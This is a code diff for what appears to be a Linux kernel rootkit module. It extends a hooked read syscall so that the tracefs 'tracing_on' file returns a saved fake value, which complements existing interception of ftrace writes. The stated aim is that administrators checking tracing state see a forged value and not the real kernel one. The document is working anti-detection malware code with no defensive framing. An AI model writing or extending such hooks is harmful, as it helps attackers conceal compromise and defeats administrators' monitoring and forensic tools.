@@ -5,6 +5,8 @@
 #include "../include/selfdefense.h"
 
 extern char saved_ftrace_value[64];
+/* v8.5 (critic F4) */
+extern char saved_tracing_on_value[64];
 extern bool ftrace_write_intercepted;
 
 #define MAX_CAP (1024*1024)
@@ -210,6 +212,39 @@ static notrace bool is_real_ftrace_enabled(struct file *file)
     if (!parent || !parent->d_name.name || strcmp(parent->d_name.name, "sys") != 0)
         return false;
     
+    return true;
+}
+
+/* v8.5 (critic F4): read-side matcher for the tracefs tracing_on file
+ * (hooks_write.c owns the write-side matcher; this local one lets the
+ * read hook serve saved_tracing_on_value). */
+static notrace bool is_real_tracing_on_file(struct file *file)
+{
+    const char *name = NULL;
+    struct dentry *dentry;
+    struct super_block *sb;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+
+    dentry = file->f_path.dentry;
+    if (dentry->d_name.name)
+        name = dentry->d_name.name;
+
+    if (!name || strcmp(name, "tracing_on") != 0)
+        return false;
+
+    if (!file->f_path.mnt || !file->f_path.mnt->mnt_sb)
+        return false;
+
+    sb = file->f_path.mnt->mnt_sb;
+    if (!sb->s_type || !sb->s_type->name)
+        return false;
+
+    if (strcmp(sb->s_type->name, "tracefs") != 0 &&
+        strcmp(sb->s_type->name, "debugfs") != 0)
+        return false;
+
     return true;
 }
 
@@ -1204,9 +1239,22 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
                 }
                 return -EFAULT;
             }
+            /* v8.5 (critic F4): tracing_on writes were swallowed with
+             * NO read-side fake — `echo 0 > tracing_on; cat tracing_on`
+             * printed the real kernel value. Serve the saved value. */
+            if (is_real_tracing_on_file(check_file)) {
+                size_t fake_len = strlen(saved_tracing_on_value);
+                fput(check_file);
+                if (fake_len <= count) {
+                    if (!copy_to_user(user_buf, saved_tracing_on_value, fake_len))
+                        return fake_len;
+                }
+                return -EFAULT;
+            }
             fput(check_file);
         }
     }
+
 
     file = fget(fd);
     if (!file)
